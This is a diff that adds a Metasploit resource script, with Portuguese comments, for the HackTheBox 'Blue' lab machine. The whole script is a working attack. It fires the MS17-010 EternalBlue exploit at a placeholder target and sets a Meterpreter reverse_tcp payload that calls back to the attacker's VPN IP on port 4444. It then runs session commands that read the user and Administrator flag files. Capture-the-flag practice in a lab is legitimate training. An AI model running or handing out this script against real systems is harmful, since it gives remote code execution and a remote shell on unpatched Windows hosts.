@@ -1,0 +1,16 @@
+# HackTheBox — Blue (MS17-010 EternalBlue)
+# Uso: msfconsole -q -r blue.rc   (troque <target> e <vpn-ip>)
+# Se travar em "Sending all but last fragment", baixe a MTU do tun da VPN (ver README).
+use exploit/windows/smb/ms17_010_eternalblue
+set RHOSTS <target>
+set LHOST <vpn-ip>
+set LPORT 4444
+set payload windows/x64/meterpreter/reverse_tcp
+exploit -z
+sleep 8
+sessions -l
+sessions -C "getuid" -i 1
+sessions -C "cat C:/Users/haris/Desktop/user.txt" -i 1
+sessions -C "cat C:/Users/Administrator/Desktop/root.txt" -i 1
+sleep 3
+exit -y
